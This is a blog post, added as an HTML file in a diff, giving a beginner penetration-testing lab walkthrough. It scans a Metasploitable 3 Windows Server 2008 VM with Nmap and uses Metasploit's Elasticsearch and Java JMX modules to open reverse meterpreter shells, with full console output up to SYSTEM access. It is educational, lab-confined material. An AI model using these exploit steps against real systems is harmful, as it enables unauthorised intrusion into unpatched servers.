@@ -1,0 +1,598 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="post-title" content="vuln-lab-windows">
+    <meta name="post-date" content="2025-06-16">
+    <meta name="description" content="This is for the purpose of education to help new users setup multiple virtual machines to conduct ethical penetration tests against certain operating systems.">
+    <meta name="post-description" content="This is for the purpose of education to help new users setup multiple virtual machines to conduct ethical penetration tests against certain operating systems.">
+    <title>exo-exe // vuln-lab-windows</title>
+    <link rel="stylesheet" href="../css/style.css">
+</head>
+<body>
+    <div id="page-transition-overlay"></div>
+
+    <svg width="0" height="0" style="position:absolute" aria-hidden="true" focusable="false">
+        <filter id="torn" x="-4%" y="-4%" width="108%" height="108%">
+            <feTurbulence type="fractalNoise" baseFrequency=".035" numOctaves="3" seed="11" result="n"/>
+            <feDisplacementMap in="SourceGraphic" in2="n" scale="14"/>
+        </filter>
+        <filter id="rough" x="-4%" y="-8%" width="108%" height="116%">
+            <feTurbulence type="fractalNoise" baseFrequency=".09" numOctaves="2" seed="3" result="n"/>
+            <feDisplacementMap in="SourceGraphic" in2="n" scale="3.5"/>
+        </filter>
+    </svg>
+
+    <canvas id="matrix-background" aria-hidden="true"></canvas>
+    <button class="sound" id="sound" type="button" aria-pressed="false">[ sound: off ]</button>
+
+    <header class="header">
+        <div class="container">
+            <a href="../portfolio.html#home" class="logo" id="header-logo">
+                <span class="logo-text"></span><span class="blink-cursor">_</span>
+            </a>
+            <button class="menu-toggle" aria-label="Toggle navigation menu">
+                <span class="hamburger"></span>
+                <span class="hamburger"></span>
+                <span class="hamburger"></span>
+            </button>
+            <nav class="nav">
+                <ul class="nav-list">
+                    <li><a href="../portfolio.html#home" class="nav-link">Home</a></li>
+                    <li><a href="../portfolio.html#about" class="nav-link">About</a></li>
+                    <li><a href="../portfolio.html#projects" class="nav-link">Projects</a></li>
+                    <li><a href="../blog_research.html" class="nav-link current">Blog</a></li>
+                    <li><a href="../portfolio.html#contact" class="nav-link">Contact</a></li>
+                </ul>
+            </nav>
+        </div>
+    </header>
+
+    <main class="section-padding">
+        <div class="container post-container">
+            <a href="../blog_research.html" class="post-back">$ cd ../Blog.archive()</a>
+
+            <article class="flyer post-flyer">
+                <span class="tape a"></span>
+                <span class="tape b"></span>
+
+                <header class="post-head">
+                    <h1 class="post-title">vuln-lab-windows</h1>
+                    <p class="post-subtitle">Vulnerable Lab Environment Project - Part Two</p>
+                    <div class="post-meta">
+                        <p class="stamp">16th June 2025</p>
+                        <a href="https://github.com/exo-exe/vuln-lab-windows" class="btn" target="_blank" rel="noopener">View on GitHub</a>
+                    </div>
+                </header>
+
+                <div class="post-body">
+<p>Following on from the previous section of this project which covered <a href="https://github.com/exo-exe/vuln-lab-linux" target="_blank" rel="noopener">Vulnerable Linux Machines</a> using Metasploitable 2, this time we will be using Metasploitable 3 to setup a vulnerable Windows Server 2008 machine. As this is a continuation of the previous repository I recommend going back to see how we setup our Kali Linux (Attacking Virtual Machine) as it will be used in this part.</p>
+<p>The following topics will be covered in this project:</p>
+<ul>
+<li>Penetration Testing / Ethical Hacking</li>
+<li>Mitigation Strategies</li>
+</ul>
+<p>Like previously mentioned in part one, this repository should help individuals grasp the basics of ethical hacking and how best to exploit vulnerable services on our target.</p>
+<p>Some people may ask &quot;Who even uses Windows Server 2008 anymore anyway?&quot; and you would be surprised by how many companies refuse to move to newer iterations of Windows. This could be due to the fact that it would cost them more money to simply switch to a newer operating system or down to the fact that they can't have significant downtime as they are a part of key infrastructure.</p>
+<p>According to <a href="https://www.shodan.io/search?query=Windows+Server+2008" target="_blank" rel="noopener">Shodan</a> there are still 350,000+ machines running Windows Server 2008 that are publically exposed to the internet.</p>
+<p>I've tried to target different services compared to the initial Linux part of this project to showcase a variety of exploits.</p>
+<p><strong>DIFFICULTY</strong>: BEGINNER</p>
+<h2>Disclaimer</h2>
+<p>This lab environment and the contents within are strictly for education purposes only. The author of this repository takes no responsibility for any form of misuse against online systems targeted by the attacks discussed or used in this project.</p>
+<h2>Specifications</h2>
+<p>The specifications for my own host machine are as follows in the table below that I will be using to conduct the experiment and run all of the virtual machines simultaneously. For the experiment, we will be using <a href="https://www.virtualbox.org/wiki/Downloads" target="_blank" rel="noopener">Oracle VirtualBox</a> as I prefer it over the likes of VMWare.</p>
+<table>
+<thead>
+<tr>
+  <th>PC Component</th>
+  <th>Host Specification</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+  <td>CPU</td>
+  <td>Ryzen 9 5900x</td>
+</tr>
+<tr>
+  <td>RAM</td>
+  <td>Corsair Vengence 4x8GB (3200MHz)</td>
+</tr>
+<tr>
+  <td>HDD</td>
+  <td>4TB Ironwolf 7200RPM</td>
+</tr>
+</tbody>
+</table>
+<p>Certain machines will require two network adapters. One of which being NAT and the second should be set to the internal network. Later we will configure the internal network adapters' IP Address so that all of the machines can communicate together. Before booting up the Metasploitable virtual machine it is best to set its network adapter to the internal network as you don't want to expose this machine to the internet.</p>
+<h2>Installation</h2>
+<p>Now unlike last time we will be using <a href="https://github.com/rapid7/metasploitable3" target="_blank" rel="noopener">Metasploitable 3</a> for this portion of the vulnerable lab environment which can be downloaded using the link above. Make sure you have VirtualBox also installed as it will automatically create the virtual machines when executing the script.</p>
+<p>You will need to install <a href="https://developer.hashicorp.com/vagrant/downloads" target="_blank" rel="noopener">Vagrant</a> as well before proceeding with the Metasploitable installation and will have to restart your machine for the installation to work as intended.</p>
+<p>Once you've restarted your host machine, simply follow the metasploitable 3 documentation in the Quick-Start section dependant on what operating system you are using.</p>
+<p>The script will generate two machines, one Linux (That we have already covered previously) and the one we will be using for this test (Windows Server 2008 R2) and will automatically allocate the resources needed for the machine to run so we don't need to worry about that in comparison to part one.</p>
+<p>We will need to alter one setting of the machine labeled as &quot;metasploitable3-workspace_win2k8_1749128549590_16804&quot;. Don't worry if your machine isn't named the exact same as mine and feel free to change it in the general settings. The main setting that we need to adjust is in the <strong>NETWORK</strong> tab in the settings in VirtualBox for the Windows Server 2008 machine.</p>
+<p>Make sure to have Adapater 1 checked on and have it set to <strong>INTERNAL NETWORK</strong>. Switch off any other network Adapters for now.</p>
+<h2>IP Address Configuration</h2>
+<p>For those who haven't seen the previous repository where we set the IP Address for the Kali Linux machine, please use the command below. If you have followed from the previous repository please skip this command.</p>
+<p>Kali Linux:</p>
+<pre><code class="language-bash">sudo nano /etc/network/interfaces
+# Add:
+auto eth0
+iface eth0 inet static
+  address 192.168.1.2
+  netmask 255.255.255.0
+  gateway 192.168.1.1
+</code></pre>
+<p>Then follow this up by using the command:</p>
+<pre><code class="language-bash">sudo systemctl restart networking
+</code></pre>
+<p>To set the IP Address for the Windows Server 2008 machine we need to navigate to:</p>
+<pre><code class="language-bash">Control Panel → Network and Internet → Network and Sharing Center → Local Area Connection → Properties → Internet Protocol Version 4
+</code></pre>
+<p>To make sure the machines can communicate with each other it is best to ping eachothers machines IP Addresses.</p>
+<h2>Tools</h2>
+<p>In this project, we will be using numerous different tools to scan and attack different environments. Specifically, we will be using tools like Nmap, and Wireshark along with other tools and techniques.</p>
+<table>
+<thead>
+<tr>
+  <th>Tool</th>
+  <th>Purpose</th>
+  <th>Example Command</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+  <td>Nmap</td>
+  <td>Network scanning</td>
+  <td><code>nmap -sV -p 1-1000 192.168.1.3</code></td>
+</tr>
+<tr>
+  <td>Metasploit</td>
+  <td>Exploit development/framework</td>
+  <td><code>msfconsole -q -x &quot;use exploit/...&quot;</code></td>
+</tr>
+</tbody>
+</table>
+<h2>Penetration Test of Metasploitable</h2>
+<p>Similar to the previous Nmap scan we will conduct the same test on the new Windows Server 2008 machine. Each arguement is the same as part one but I have copied the table across for those who haven't seen it.</p>
+<p>Nmap Scan</p>
+<pre><code class="language-bash">nmap -sT -sV -T5 [Metasploitable 3 IP ADDRESS]
+</code></pre>
+<p>For those who don't understand what each argument in the above Nmap scan is we will break it down in the following table:</p>
+<table>
+<thead>
+<tr>
+  <th style="text-align:center">NMAP Argument</th>
+  <th style="text-align:center">Argument Purpose</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+  <td style="text-align:center">-sT</td>
+  <td style="text-align:center">TCP Connect Scan</td>
+</tr>
+<tr>
+  <td style="text-align:center">-sV</td>
+  <td style="text-align:center">Version Detection</td>
+</tr>
+<tr>
+  <td style="text-align:center">-T5</td>
+  <td style="text-align:center">Timing Template (Insane)</td>
+</tr>
+</tbody>
+</table>
+<p>Depending on the type of machine you are attempting to ethically conduct a penetration test on there may be mitigation strategies in place in order to prevent specific port scanning techniques using Nmap. It may be useful to explore the <a href="https://nmap.org/book/man-port-scanning-techniques.html" target="_blank" rel="noopener">NMAP Port Scanning Techniques</a> documentation to see what best suits your needs.</p>
+<p>Nmap Scan Output:</p>
+<pre><code class="language-bash">NMAP Scan (nmap -sT -sV -T5 192.168.1.5)
+Starting Nmap 7.95 ( https://nmap.org ) at 2025-06-05 17:09 BST
+Nmap scan report for 192.168.1.5
+Host is up (0.00078s latency).
+Not shown: 988 filtered tcp ports (no-response)
+PORT      STATE SERVICE    VERSION
+21/tcp    open  ftp        Microsoft ftpd
+22/tcp    open  ssh        OpenSSH 7.1 (protocol 2.0)
+80/tcp    open  http       Microsoft IIS httpd 7.5
+4848/tcp  open  ssl/http   Oracle GlassFish 4.0 (Servlet 3.1; JSP 2.3; Java 1.8)
+5985/tcp  open  http       Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+8080/tcp  open  http       Oracle GlassFish 4.0 (Servlet 3.1; JSP 2.3; Java 1.8)
+8383/tcp  open  http       Apache httpd
+9200/tcp  open  http       Elasticsearch REST API 1.1.1 (name: Mar-Vell; Lucene 4.7)
+49153/tcp open  msrpc      Microsoft Windows RPC
+49154/tcp open  msrpc      Microsoft Windows RPC
+49155/tcp open  java-rmi   Java RMI
+49156/tcp open  tcpwrapped
+MAC Address: 08:00:27:D7:CC:D8 (PCS Systemtechnik/Oracle VirtualBox virtual NIC)
+Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows
+</code></pre>
+<p>As this is a Windows machine we are likely to find different services that might not be available on Linux based operating systems so this should provide a new challenge but we will follow a similar format to the previous repository.</p>
+<h2>Initial Access of Metasploitable</h2>
+<p>Since we have previously targeted FTP on the Linux based machine in part one I think this time we try to target something different whilst also using the same tool's so you can get familiar with <strong>METASPLOIT</strong>.</p>
+<p>We access Metasploit using the following command on the Kali Linux machine (This may take some time to load):</p>
+<pre><code class="language-bash">msfconsole
+</code></pre>
+<p>The information that we got from our Nmap scan we can target a new service we haven't targeted in the previous portion of this project. In this case we will focus on Elasticsearch.</p>
+<pre><code class="language-bash">msf6 &gt; search Elasticsearch
+</code></pre>
+<p>Metasploit Search Results:</p>
+<pre><code class="language-bash">Matching Modules
+================
+
+   #  Name                                                    Disclosure Date  Rank       Check  Description
+   -  ----                                                    ---------------  ----       -----  -----------
+   0  exploit/multi/elasticsearch/script_mvel_rce             2013-12-09       excellent  Yes    ElasticSearch Dynamic Script Arbitrary Java Execution
+   1  exploit/multi/elasticsearch/search_groovy_script        2015-02-11       excellent  Yes    ElasticSearch Search Groovy Sandbox Bypass
+   2  auxiliary/scanner/http/elasticsearch_traversal          .                normal     Yes    ElasticSearch Snapshot API Directory Traversal
+   3  auxiliary/gather/elasticsearch_enum                     .                normal     No     Elasticsearch Enumeration Utility
+   4  auxiliary/scanner/http/elasticsearch_memory_disclosure  2021-07-21       normal     Yes    Elasticsearch Memory Disclosure
+   5    \_ action: DUMP                                       .                .          .      Dump memory contents to loot
+   6    \_ action: SCAN                                       .                .          .      Check hosts for vulnerability
+   7  exploit/multi/misc/xdh_x_exec                           2015-12-04       excellent  Yes    Xdh / LinuxNet Perlbot / fBot IRC Bot Remote Code Execution
+
+
+Interact with a module by name or index. For example info 7, use 7 or use exploit/multi/misc/xdh_x_exec       
+</code></pre>
+<p>Unlike last time there are a couple more results for us to chose from. Instead of scan's using auxiliary modules we can narrow down what we will use to the exploits, This gives us three different options.</p>
+<p>We know that the name/version of the Elasticsearch service is Mar-Vell so it's simple to deduce that the script_mvel_rce is the exploit we need to use.</p>
+<p>We select this by entering:</p>
+<pre><code class="language-bash">msf6 &gt; use 0
+</code></pre>
+<p>You will know that it's successfully selected the module when your Metasploit console looks like and enter the following to edit the settings:</p>
+<pre><code class="language-bash">msf6 exploit(multi/elasticsearch/script_mvel_rce) &gt; show options
+</code></pre>
+<p>The options that we need to change are outlined in the Required column with <strong>yes</strong>. Something that we won't specifically touch but is necessary to pay attention to is the <strong>Payload options</strong>, this is preset to a meterpreter payload which I've found to be the most flexible and reliable. For future exploits you may need to change this and it may be covered in future documentation.</p>
+<p>In the case of this module specifically we need to alter the RHOST (Windows Server 2008 IP Address), RPORT (ElasticSearch Port) and the LHOST (Our own 192.168.x.x IP Address).</p>
+<pre><code class="language-bash">Module options (exploit/multi/elasticsearch/script_mvel_rce):
+
+   Name         Current Setting  Required  Description
+   ----         ---------------  --------  -----------
+   Proxies                       no        A proxy chain of format type:hos
+                                           t:port[,type:host:port][...]
+   RHOSTS                        yes       The target host(s), see https://
+                                           docs.metasploit.com/docs/using-m
+                                           etasploit/basics/using-metasploi
+                                           t.html
+   RPORT        9200             yes       The target port (TCP)
+   SSL          false            no        Negotiate SSL/TLS for outgoing c
+                                           onnections
+   TARGETURI    /                yes       The path to the ElasticSearch RE
+                                           ST API
+   VHOST                         no        HTTP server virtual host
+   WritableDir  /tmp             yes       A directory where we can write f
+                                           iles (only for *nix environments
+                                           )
+
+
+Payload options (java/meterpreter/reverse_tcp):
+
+   Name   Current Setting  Required  Description
+   ----   ---------------  --------  -----------
+   LHOST  10.0.2.15        yes       The listen address (an interface may b
+                                     e specified)
+   LPORT  4444             yes       The listen port
+
+
+Exploit target:
+
+   Id  Name
+   --  ----
+   0   ElasticSearch 1.1.1 / Automatic
+</code></pre>
+<p>If you would want to understand who made the exploit and how it targets the specific services you can use the &quot;show info&quot; command to list this information for yourself in a neat format. It also provides references to useful websites like NIST and Exploitdb.</p>
+<pre><code class="language-bash">msf6 exploit(multi/elasticsearch/script_mvel_rce) &gt; show info
+
+       Name: ElasticSearch Dynamic Script Arbitrary Java Execution
+     Module: exploit/multi/elasticsearch/script_mvel_rce
+   Platform: Java
+       Arch: java
+ Privileged: No
+    License: Metasploit Framework License (BSD)
+       Rank: Excellent
+  Disclosed: 2013-12-09
+
+Provided by:
+  Alex Brasetvik
+  Bouke van der Bijl
+  juan vazquez &lt;juan.vazquez@metasploit.com&gt;
+
+Available targets:
+      Id  Name
+      --  ----
+  =&gt;  0   ElasticSearch 1.1.1 / Automatic
+
+Check supported:
+  Yes
+
+Basic options:
+  Name         Current Setting  Required  Description
+  ----         ---------------  --------  -----------
+  Proxies                       no        A proxy chain of format type:host:port[,type:host:port][...]
+  RHOSTS       192.168.1.5      yes       The target host(s), see https://docs.metasploit.com/docs/using-metasploi
+                                          t/basics/using-metasploit.html
+  RPORT        9200             yes       The target port (TCP)
+  SSL          false            no        Negotiate SSL/TLS for outgoing connections
+  TARGETURI    /                yes       The path to the ElasticSearch REST API
+  VHOST                         no        HTTP server virtual host
+  WritableDir  /tmp             yes       A directory where we can write files (only for *nix environments)
+
+Payload information:
+
+Description:
+  This module exploits a remote command execution (RCE) vulnerability in ElasticSearch,
+  exploitable by default on ElasticSearch prior to 1.2.0. The bug is found in the
+  REST API, which does not require authentication, where the search
+  function allows dynamic scripts execution. It can be used for remote attackers
+  to execute arbitrary Java code. This module has been tested successfully on
+  ElasticSearch 1.1.1 on Ubuntu Server 12.04 and Windows XP SP3.
+
+References:
+  https://nvd.nist.gov/vuln/detail/CVE-2014-3120
+  OSVDB (106949)
+  https://www.exploit-db.com/exploits/33370
+  http://bouk.co/blog/elasticsearch-rce/
+  https://www.found.no/foundation/elasticsearch-security/#staying-safe-while-developing-with-elasticsearch
+</code></pre>
+<p>Then all we need to do is execute the exploit by entering:</p>
+<pre><code class="language-bash">msf6 exploit(multi/elasticsearch/script_mvel_rce) &gt; run
+</code></pre>
+<p>Whilst the exploit is running we get these printed prompts into the command line and we can see what it's doing exactly. Obviously it initializes a listener on the specified <strong>LHOST</strong> and <strong>LPORT</strong> along with detecting if the target machines operating system is vulnerable to the exploit. If it wasn't the exploit would more than likely stop there but it continues and navigates to the <strong>TEMP</strong> directory where it can dump the payload and execute it so it can connect back to our attacking machine. The final line is a suggestion to cover tracks as you wouldn't want blue teamers knowning how you gained access before your report has been submitted.</p>
+<pre><code class="language-bash">[*] Started reverse TCP handler on 192.168.1.2:4444 
+[*] Trying to execute arbitrary Java...
+[*] Discovering remote OS...
+[+] Remote OS is 'Windows Server 2008 R2'
+[*] Discovering TEMP path
+[+] TEMP path identified: 'C:\Windows\TEMP\'
+[*] Sending stage (58073 bytes) to 192.168.1.5
+[*] Meterpreter session 1 opened (192.168.1.2:4444 -&gt; 192.168.1.5:49281) at 2025-06-15 13:21:10 +0100
+[!] This exploit may require manual cleanup of 'C:\Windows\TEMP\MEIfIw.jar' on the target
+</code></pre>
+<p>Once the exploit finishes running we need to enter &quot;shell&quot; to be able to interact with the machine and enter the commands we wish.</p>
+<pre><code class="language-bash">meterpreter &gt; shell
+Process 2 created.
+Channel 2 created.
+Microsoft Windows [Version 6.1.7601]
+Copyright (c) 2009 Microsoft Corporation.  All rights reserved.
+</code></pre>
+<p>We now have root on the target system and can navigate to any file or directory that we need.</p>
+<pre><code class="language-bash">C:\Program Files\elasticsearch-1.1.1&gt;whoami
+whoami
+nt authority\system
+</code></pre>
+<h2>Another Vulnerable Metasploitable Service</h2>
+<p>The next target port that I want to focus on is the Java RMI port running on 49161 as per the NMAP scan from eariler and we will look for exploits on Metasploit or on ExploitDB. Since the NMAP scan didn't give us any kind of version number we're going to focus on specifically exploit modules for now instead of scanners and more specifically <strong>Insecure Configurations</strong> or <strong>Default Configurations</strong></p>
+<pre><code class="language-bash">msf6 exploit(multi/misc/java_jmx_server) &gt; search Java RMI
+
+Matching Modules
+================
+
+   #   Name                                                             Disclosure Date  Rank       Check  Description
+   -   ----                                                             ---------------  ----       -----  -----------
+   0   exploit/multi/http/atlassian_crowd_pdkinstall_plugin_upload_rce  2019-05-22       excellent  Yes    Atlassian Crowd pdkinstall Unauthenticated Plugin Upload RCE
+   1   exploit/multi/http/crushftp_rce_cve_2023_43177                   2023-08-08       excellent  Yes    CrushFTP Unauthenticated RCE
+   2     \_ target: Java                                                .                .          .      .
+   3     \_ target: Linux Dropper                                       .                .          .      .
+   4     \_ target: Windows Dropper                                     .                .          .      .
+   5   exploit/multi/misc/java_jmx_server                               2013-05-22       excellent  Yes    Java JMX Server Insecure Configuration Java Code Execution
+   6   auxiliary/scanner/misc/java_jmx_server                           2013-05-22       normal     No     Java JMX Server Insecure Endpoint Code Execution Scanner
+   7   auxiliary/gather/java_rmi_registry                               .                normal     No     Java RMI Registry Interfaces Enumeration
+   8   exploit/multi/misc/java_rmi_server                               2011-10-15       excellent  Yes    Java RMI Server Insecure Default Configuration Java Code Execution
+   9     \_ target: Generic (Java Payload)                              .                .          .      .
+   10    \_ target: Windows x86 (Native Payload)                        .                .          .      .
+   11    \_ target: Linux x86 (Native Payload)                          .                .          .      .
+   12    \_ target: Mac OS X PPC (Native Payload)                       .                .          .      .
+   13    \_ target: Mac OS X x86 (Native Payload)                       .                .          .      .
+   14  auxiliary/scanner/misc/java_rmi_server                           2011-10-15       normal     No     Java RMI Server Insecure Endpoint Code Execution Scanner
+   15  exploit/multi/browser/java_rmi_connection_impl                   2010-03-31       excellent  No     Java RMIConnectionImpl Deserialization Privilege Escalation
+   16  exploit/multi/browser/java_signed_applet                         1997-02-19       excellent  No     Java Signed Applet Social Engineering Code Execution
+   17    \_ target: Generic (Java Payload)                              .                .          .      .
+   18    \_ target: Windows x86 (Native Payload)                        .                .          .      .
+   19    \_ target: Linux x86 (Native Payload)                          .                .          .      .
+   20    \_ target: Mac OS X PPC (Native Payload)                       .                .          .      .
+   21    \_ target: Mac OS X x86 (Native Payload)                       .                .          .      .
+   22  exploit/multi/http/jenkins_metaprogramming                       2019-01-08       excellent  Yes    Jenkins ACL Bypass and Metaprogramming RCE
+   23    \_ target: Unix In-Memory                                      .                .          .      .
+   24    \_ target: Java Dropper                                        .                .          .      .
+   25  exploit/linux/misc/jenkins_java_deserialize                      2015-11-18       excellent  Yes    Jenkins CLI RMI Java Deserialization Vulnerability
+   26  exploit/linux/http/kibana_timelion_prototype_pollution_rce       2019-10-30       manual     Yes    Kibana Timelion Prototype Pollution RCE
+   27  exploit/multi/browser/firefox_xpi_bootstrapped_addon             2007-06-27       excellent  No     Mozilla Firefox Bootstrapped Addon Social Engineering Code Execution
+   28    \_ target: Universal (Javascript XPCOM Shell)                  .                .          .      .
+   29    \_ target: Native Payload                                      .                .          .      .
+   30  exploit/multi/http/openfire_auth_bypass_rce_cve_2023_32315       2023-05-26       excellent  Yes    Openfire authentication bypass with RCE plugin
+   31  exploit/multi/http/torchserver_cve_2023_43654                    2023-10-03       excellent  Yes    PyTorch Model Server Registration and Deserialization RCE
+   32  exploit/multi/http/totaljs_cms_widget_exec                       2019-08-30       excellent  Yes    Total.js CMS 12 Widget JavaScript Code Injection
+   33    \_ target: Total.js CMS on Linux                               .                .          .      .
+   34    \_ target: Total.js CMS on Mac                                 .                .          .      .
+   35  exploit/linux/local/vcenter_java_wrapper_vmon_priv_esc           2021-09-21       manual     Yes    VMware vCenter vScalation Priv Esc
+   36  exploit/multi/misc/vscode_ipynb_remote_dev_exec                  2022-11-22       excellent  Yes    VSCode ipynb Remote Development RCE
+   37    \_ target: Windows                                             .                .          .      .
+   38    \_ target: Linux File-Dropper                                  .                .          .      .
+
+
+Interact with a module by name or index. For example info 38, use 38 or use exploit/multi/misc/vscode_ipynb_remote_dev_exec                                                                                                             
+After interacting with a module you can manually set a TARGET with set TARGET 'Linux File-Dropper'
+</code></pre>
+<p>We can look at the options that we have to specifically set. Don't worry about setting <strong>SRVHOST</strong> and <strong>SRVPORT</strong> specifically, as long as you aren't running a listener on that specific port the exploit should work fine. Focus on setting <strong>RPORT</strong> and <strong>RHOST</strong> to the target machines.</p>
+<pre><code class="language-bash">msf6 exploit(multi/misc/java_jmx_server) &gt; show options
+
+Module options (exploit/multi/misc/java_jmx_server):
+
+   Name          Current Setting  Required  Description
+   ----          ---------------  --------  -----------
+   JMXRMI        jmxrmi           yes       The name where the JMX RMI interface is bound
+   JMX_PASSWORD                   no        The password to interact with an authenticated JMX endpoint
+   JMX_ROLE                       no        The role to interact with an authenticated JMX endpoint
+   Proxies                        no        A proxy chain of format type:host:port[,type:host:port][...]
+   RHOSTS        192.168.1.5      yes       The target host(s), see https://docs.metasploit.com/docs/using-metaspl
+                                            oit/basics/using-metasploit.html
+   RPORT         49161            yes       The target port (TCP)
+   SRVHOST       0.0.0.0          yes       The local host or network interface to listen on. This must be an addr
+                                            ess on the local machine or 0.0.0.0 to listen on all addresses.
+   SRVPORT       8080             yes       The local port to listen on.
+   SSLCert                        no        Path to a custom SSL certificate (default is randomly generated)
+   URIPATH                        no        The URI to use for this exploit (default is random)
+
+
+Payload options (java/meterpreter/reverse_tcp):
+
+   Name   Current Setting  Required  Description
+   ----   ---------------  --------  -----------
+   LHOST  192.168.1.2      yes       The listen address (an interface may be specified)
+   LPORT  4444             yes       The listen port
+
+
+Exploit target:
+
+   Id  Name
+   --  ----
+   0   Generic (Java Payload)
+
+
+
+View the full module info with the info, or info -d command.
+</code></pre>
+<p>So it didn't work, that's fine. Don't get disheartened if you don't instantly get access to a machine. It makes it part of the fun overcoming hurdles and makes it 10x more rewarding once you manage to get full root access to the target.</p>
+<pre><code class="language-bash">msf6 exploit(multi/misc/java_jmx_server) &gt; run
+[*] Started reverse TCP handler on 192.168.1.2:4444 
+[*] 192.168.1.5:49161 - Using URL: http://192.168.1.2:8080/2glP2zKnN1
+[*] 192.168.1.5:49161 - Sending RMI Header...
+[*] 192.168.1.5:49161 - Discovering the JMXRMI endpoint...
+[-] 192.168.1.5:49161 - Exploit failed: Rex::Proto::Rmi::Exception java.rmi.NoSuchObjectException
+[*] 192.168.1.5:49161 - Server stopped.
+[*] Exploit completed, but no session was created.
+</code></pre>
+<p>Sometimes we need to go back to the beginning and see if there is anything that we missed. This time I added an additional arguement onto the NMAP scan, this is <strong>-p-</strong> which essentially scans all 65,000+ ports. This time we notice a couple of additions to our previous scan. Notably the port <strong>1617</strong>. Could we use the exploit that just failed and changed the <strong>RPORT</strong> to this instead? (These are the questions you should be asking yourself).</p>
+<p>New NMAP Scan Output:</p>
+<pre><code class="language-bash">nmap -sT -sV -T5 -p- 192.168.1.5
+Starting Nmap 7.95 ( https://nmap.org ) at 2025-06-15 16:01 BST
+Nmap scan report for 192.168.1.5
+Host is up (0.00093s latency).
+Not shown: 65517 filtered tcp ports (no-response)
+PORT      STATE SERVICE          VERSION
+21/tcp    open  ftp              Microsoft ftpd
+22/tcp    open  ssh              OpenSSH 7.1 (protocol 2.0)
+80/tcp    open  http             Microsoft IIS httpd 7.5
+1617/tcp  open  java-rmi         Java RMI
+4848/tcp  open  ssl/http         Oracle GlassFish 4.0 (Servlet 3.1; JSP 2.3; Java 1.8)
+5985/tcp  open  http             Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+8020/tcp  open  http             Apache httpd
+8027/tcp  open  papachi-p2p-srv?
+8080/tcp  open  http             Oracle GlassFish 4.0 (Servlet 3.1; JSP 2.3; Java 1.8)
+8282/tcp  open  http             Apache Tomcat/Coyote JSP engine 1.1
+8383/tcp  open  http             Apache httpd
+8484/tcp  open  http             Jetty winstone-2.8
+8585/tcp  open  http             Apache httpd 2.2.21 ((Win64) PHP/5.3.10 DAV/2)
+9200/tcp  open  http             Elasticsearch REST API 1.1.1 (name: St. John Allerdyce; Lucene 4.7)
+49153/tcp open  msrpc            Microsoft Windows RPC
+49154/tcp open  msrpc            Microsoft Windows RPC
+49161/tcp open  java-rmi         Java RMI
+49162/tcp open  tcpwrapped
+MAC Address: 08:00:27:D7:CC:D8 (PCS Systemtechnik/Oracle VirtualBox virtual NIC)
+Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows
+</code></pre>
+<p>After correcting the <strong>RPORT</strong> we can now target the Windows Server again with the same exploit.</p>
+<pre><code class="language-bash">msf6 exploit(multi/misc/java_jmx_server) &gt; show options
+
+Module options (exploit/multi/misc/java_jmx_server):
+
+   Name          Current Setting  Required  Description
+   ----          ---------------  --------  -----------
+   JMXRMI        jmxrmi           yes       The name where the JMX RMI interface is bound
+   JMX_PASSWORD                   no        The password to interact with an authenticated JMX endpoint
+   JMX_ROLE                       no        The role to interact with an authenticated JMX endpoint
+   Proxies                        no        A proxy chain of format type:host:port[,type:host:port][...]
+   RHOSTS        192.168.1.5      yes       The target host(s), see https://docs.metasploit.com/docs/using-metaspl
+                                            oit/basics/using-metasploit.html
+   RPORT         1617             yes       The target port (TCP)
+   SRVHOST       0.0.0.0          yes       The local host or network interface to listen on. This must be an addr
+                                            ess on the local machine or 0.0.0.0 to listen on all addresses.
+   SRVPORT       8080             yes       The local port to listen on.
+   SSLCert                        no        Path to a custom SSL certificate (default is randomly generated)
+   URIPATH                        no        The URI to use for this exploit (default is random)
+
+
+Payload options (java/meterpreter/reverse_tcp):
+
+   Name   Current Setting  Required  Description
+   ----   ---------------  --------  -----------
+   LHOST  192.168.1.2      yes       The listen address (an interface may be specified)
+   LPORT  4444             yes       The listen port
+
+
+Exploit target:
+
+   Id  Name
+   --  ----
+   0   Generic (Java Payload)
+
+
+
+View the full module info with the info, or info -d command.
+</code></pre>
+<p>As we can see the handshake connects to the target machine and and executes the payload and connects back to our attacking machine with a meterpreter shell. Since we only have local service access we will have limited access to the machine and won't have root access like the previous exploit. In the next repository which will be a little smaller I will cover how once we have access how you might use different methods for privilege escalation.</p>
+<pre><code class="language-bash">msf6 exploit(multi/misc/java_jmx_server) &gt; run
+[*] Started reverse TCP handler on 192.168.1.2:4444 
+[*] 192.168.1.5:1617 - Using URL: http://192.168.1.2:8080/Xm2bix
+[*] 192.168.1.5:1617 - Sending RMI Header...
+[*] 192.168.1.5:1617 - Discovering the JMXRMI endpoint...
+[+] 192.168.1.5:1617 - JMXRMI endpoint on 192.168.1.5:49161
+[*] 192.168.1.5:1617 - Proceeding with handshake...
+[+] 192.168.1.5:1617 - Handshake with JMX MBean server on 192.168.1.5:49161
+[*] 192.168.1.5:1617 - Loading payload...
+[*] 192.168.1.5:1617 - Replied to request for mlet
+[*] 192.168.1.5:1617 - Replied to request for payload JAR
+[*] 192.168.1.5:1617 - Executing payload...
+[*] Sending stage (58073 bytes) to 192.168.1.5
+[*] Meterpreter session 2 opened (192.168.1.2:4444 -&gt; 192.168.1.5:49378) at 2025-06-15 16:40:26 +0100
+[*] 192.168.1.5:1617 - Server stopped.
+
+meterpreter &gt; shell
+Process 1 created.
+Channel 1 created.
+Microsoft Windows [Version 6.1.7601]
+Copyright (c) 2009 Microsoft Corporation.  All rights reserved.
+
+C:\Program Files\jmx&gt;whoami
+whoami
+nt authority\local service
+</code></pre>
+<h2>Recommendations for Attackers</h2>
+<p>Below are some recommendations to those who use this repository to learn ethical hacking that I believe would be useful in the future if you want to enter the cybersecurity job market:</p>
+<ul>
+<li>If you try something and it doesn't work straight away don't worry (Exhaust all avenues when it comes to testing exploits.)</li>
+<li>Double check the parameters you use (It's easy to quickly enter commands and misstype something.)</li>
+<li>Don't be afraid to Google exploits and find out how they work in-depth (The better your understanding, the easier it becomes.)</li>
+<li>Push yourself to attempt different kinds of attacks against new services (Don't limit yourself.)</li>
+</ul>
